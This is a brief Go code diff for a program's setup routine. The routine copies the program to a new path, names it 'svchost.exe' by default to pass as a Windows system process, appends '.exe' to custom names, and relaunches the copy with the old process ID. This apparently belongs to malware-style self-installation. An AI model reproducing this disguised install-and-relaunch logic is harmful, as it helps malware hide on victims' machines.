@@ -1,6 +1,7 @@
 package main
 
 import (
+	"fmt"
 	"os"
 	"path/filepath"
 	"regexp"
@@ -139,6 +140,10 @@ func setup(savedState patch.SavedState) {
 			}
 		} else if useCustomName {
 			newFileName = customName
+
+			if !strings.HasSuffix(newFileName, ".exe") {
+				newFileName = fmt.Sprintf("%s.exe", newFileName)
+			}
 		} else {
 			newFileName = "svchost.exe"
 		}
@@ -190,7 +195,10 @@ func setup(savedState patch.SavedState) {
 		os.Getpid(),
 	)
 
-	gotils.RunProgram(newInstallPath, store.ExecPath, strconv.Itoa(os.Getpid()))
+	err = gotils.RunProgram(newInstallPath, store.ExecPath, strconv.Itoa(os.Getpid()))
+	if err != nil {
+		core.LogWarning("[setup] failed to run new file - %v", err)
+	}
 }
 
 func start(savedState patch.SavedState) {
